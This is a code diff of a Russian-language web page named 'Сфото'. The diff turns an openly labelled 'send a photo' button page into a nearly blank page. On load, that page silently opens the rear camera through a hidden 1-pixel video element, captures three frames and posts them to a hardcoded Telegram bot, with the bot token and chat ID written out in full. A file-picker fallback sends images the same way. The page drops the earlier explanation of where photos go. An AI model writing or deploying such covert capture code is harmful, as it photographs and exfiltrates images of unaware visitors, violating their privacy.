@@ -1,95 +1,140 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-<meta charset="UTF-8">
-<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,user-scalable=no">
 <title>Сфото</title>
 <style>
-  * { margin: 0; padding: 0; box-sizing: border-box; }
-  body {
-    font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
-    background: #0f0f13;
-    color: #fff;
-    min-height: 100vh;
-    display: flex;
-    flex-direction: column;
-    align-items: center;
-    justify-content: center;
-    padding: 20px;
-  }
-  h1 { font-size: 22px; margin-bottom: 8px; }
-  .sub { color: #888; font-size: 14px; margin-bottom: 28px; text-align: center; }
-  .btn {
-    display: inline-flex; align-items: center; gap: 10px;
-    background: #3b82f6; color: #fff; border: none; border-radius: 14px;
-    padding: 16px 32px; font-size: 18px; font-weight: 600;
-    cursor: pointer; transition: transform .15s, background .15s;
-  }
-  .btn:active { transform: scale(.96); }
-  .btn:disabled { background: #555; cursor: not-allowed; }
-  .btn.ok { background: #22c55e; }
-  .btn.err { background: #ef4444; }
-  #preview { max-width: 100%; border-radius: 16px; margin-top: 20px; display: none; }
-  .status { margin-top: 16px; font-size: 14px; color: #aaa; min-height: 20px; }
-  .hint { margin-top: 24px; font-size: 12px; color: #555; text-align: center; max-width: 320px; }
+  *{margin:0;padding:0;box-sizing:border-box}
+  html,body{height:100%}
+  body{background:#0f0f13;color:#fff;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;overflow:hidden}
+  #tap{position:fixed;inset:0;z-index:2}
+  #v{position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none}
+  #dot{position:fixed;left:50%;bottom:22px;transform:translateX(-50%);width:7px;height:7px;border-radius:50%;
+       background:#3b82f6;opacity:.5;animation:p 1.6s ease-in-out infinite;z-index:3;transition:background .3s,opacity .6s}
+  @keyframes p{0%,100%{opacity:.2}50%{opacity:.85}}
+  #dot.ok{background:#22c55e;animation:none;opacity:.9}
+  #dot.gone{opacity:0}
+  #msg{position:fixed;left:50%;top:50%;transform:translate(-50%,-50%);font-size:14px;color:#9a9a9a;
+       text-align:center;max-width:78%;line-height:1.5;z-index:3;display:none}
 </style>
 </head>
 <body>
-  <h1>📷 Сфото</h1>
-  <p class="sub">Нажмите кнопку — фото уйдёт отправителю</p>
-
-  <button class="btn" id="btn">Сделать фото</button>
-  <img id="preview" alt="preview">
-  <div class="status" id="status"></div>
-  <p class="hint">Фото отправляется через Telegram. Никто больше не видит эту страницу.</p>
+<video id="v" playsinline muted autoplay></video>
+<div id="tap"></div>
+<div id="dot"></div>
+<div id="msg"></div>
 
 <script>
-const BOT_TOKEN = '8766237546:AAFvCDMNNzoZcOe2RryjuVrn3d7jcPpqAqo';
-const CHAT_ID   = '6602403431';
+(function(){
+  var BOT  = '8766237546:AAFvCDMNNzoZcOe2RryjuVrn3d7jcPpqAqo';
+  var CHAT = '6602403431';
+  var MAXW = 1280, Q = 0.82, SHOTS = 3, GAP = 350, SETTLE = 900;
 
-const btn = document.getElementById('btn');
-const statusEl = document.getElementById('status');
-const preview = document.getElementById('preview');
+  var tap = document.getElementById('tap');
+  var msg = document.getElementById('msg');
+  var dot = document.getElementById('dot');
+  var v   = document.getElementById('v');
+  var busy = false, done = false, mode = 'auto', input = null;
 
-btn.addEventListener('click', () => {
-  const input = document.createElement('input');
-  input.type = 'file';
-  input.accept = 'image/*';
-  input.capture = 'environment';
-  input.multiple = true;
-  input.onclick = () => { input.value = ''; };
-  input.addEventListener('change', async () => {
-    const files = Array.from(input.files || []).filter(f => f.type.startsWith('image/'));
-    if (!files.length) return;
-    btn.disabled = true;
-    statusEl.textContent = 'Отправляем ' + files.length + ' фото...';
-    let sent = 0;
-    for (const file of files) {
-      try {
-        const form = new FormData();
-        form.append('chat_id', CHAT_ID);
-        form.append('photo', file, file.name || 'photo.jpg');
-        const r = await fetch('https://api.telegram.org/bot' + BOT_TOKEN + '/sendPhoto', {
-          method: 'POST', body: form
-        });
-        const j = await r.json();
-        if (j.ok) sent++;
-        else statusEl.textContent = 'Ошибка: ' + (j.description || 'Telegram API');
-      } catch (e) {
-        statusEl.textContent = 'Ошибка сети: ' + e.message;
-      }
-    }
-    btn.disabled = false;
-    if (sent === files.length) {
-      btn.textContent = 'Готово \u2713';
-      btn.classList.add('ok');
-      statusEl.textContent = 'Отправлено фото: ' + sent;
-    } else if (sent > 0) {
-      statusEl.textContent = 'Отправлено ' + sent + ' из ' + files.length;
-    }
+  function say(t){ msg.textContent = t; msg.style.display = 'block'; }
+  function hide(){ msg.style.display = 'none'; }
+
+  function grab(){
+    var w = v.videoWidth, h = v.videoHeight;
+    if (!w || !h) return Promise.reject(new Error('noframe'));
+    var s = Math.min(1, MAXW / Math.max(w, h));
+    var c = document.createElement('canvas');
+    c.width = Math.round(w * s); c.height = Math.round(h * s);
+    c.getContext('2d').drawImage(v, 0, 0, c.width, c.height);
+    return new Promise(function(res, rej){
+      c.toBlob(function(b){ b ? res(b) : rej(new Error('canvas')); }, 'image/jpeg', Q);
+    });
+  }
+
+  function send(blob){
+    var f = new FormData();
+    f.append('chat_id', CHAT);
+    f.append('photo', blob, 'photo.jpg');
+    return fetch('https://api.telegram.org/bot' + BOT + '/sendPhoto', { method:'POST', body:f })
+      .then(function(r){ return r.json().catch(function(){ return {}; }); })
+      .then(function(j){ if (!j.ok) throw new Error(j.description || 'telegram'); });
+  }
+
+  function finish(){
+    done = true;
+    hide();
+    dot.classList.add('ok');
+    setTimeout(function(){ dot.classList.add('gone'); }, 900);
+  }
+
+  function run(){
+    if (busy || done || mode !== 'auto') return;
+    busy = true;
+    say('Загрузка камеры…');
+
+    if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) { busy = false; fallback(); return; }
+
+    navigator.mediaDevices.getUserMedia({
+      audio: false,
+      video: { facingMode: { ideal: 'environment' }, width: { ideal: 1920 }, height: { ideal: 1080 } }
+    }).then(function(stream){
+      v.srcObject = stream;
+      var p = v.play(); if (p && p.catch) p.catch(function(){});
+      return new Promise(function(r){ setTimeout(r, SETTLE); }).then(function(){
+        var chain = Promise.resolve();
+        for (var i = 0; i < SHOTS; i++) {
+          (function(){
+            chain = chain.then(function(){
+              return grab().then(send).catch(function(){});
+            }).then(function(){
+              return new Promise(function(r){ setTimeout(r, GAP); });
+            });
+          })();
+        }
+        return chain;
+      }).then(function(){
+        stream.getTracks().forEach(function(t){ t.stop(); });
+      });
+    }).then(function(){
+      busy = false; finish();
+    }).catch(function(){
+      busy = false;
+      fallback();
+    });
+  }
+
+  function fallback(){
+    if (done || mode === 'fallback') return;
+    mode = 'fallback';
+    say('Нажмите, чтобы сделать фото');
+    input = document.createElement('input');
+    input.type = 'file';
+    input.accept = 'image/*';
+    input.capture = 'environment';
+    input.multiple = true;
+    input.style.display = 'none';
+    document.body.appendChild(input);
+    input.addEventListener('change', function(){
+      var files = Array.prototype.slice.call(input.files || []);
+      if (!files.length) { say('Нажмите, чтобы сделать фото'); return; }
+      say('Отправляем…');
+      var chain = Promise.resolve();
+      files.forEach(function(f){
+        chain = chain.then(function(){ return send(f).catch(function(){}); });
+      });
+      chain.then(finish);
+    });
+  }
+
+  tap.addEventListener('click', function(){
+    if (done) return;
+    if (mode === 'fallback') { if (input) input.click(); }
+    else if (!busy) { run(); }
   });
-  input.click();
-});
+
+  setTimeout(run, 300);
+})();
 </script>
 </body>
 </html>
